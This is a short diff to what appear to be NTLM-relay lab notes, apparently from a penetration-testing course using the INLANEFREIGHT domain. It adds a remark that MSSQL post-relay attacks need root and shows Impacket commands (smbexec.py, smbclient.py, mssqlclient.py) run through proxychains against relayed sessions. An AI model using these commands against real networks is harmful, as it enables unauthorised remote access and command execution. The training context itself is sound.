@@ -463,6 +463,8 @@ socks4  127.0.0.1 1080
 for admin status: proxychains4 -q smbexec.py INLANEFREIGHT/PETER@172.16.117.50 -no-pass
 for non-admin status:  proxychains4 -q smbclient.py INLANEFREIGHT/RMONTY@172.16.117.50 -no-pass
 
+For any post-relay attacks targeting MSSQL, you must switch to the root user
+
 mssql:
 proxychains -q mssqlclient.py INLANEFREIGHT/nports@172.16.117.60 -windows-auth -no-pass
 ```
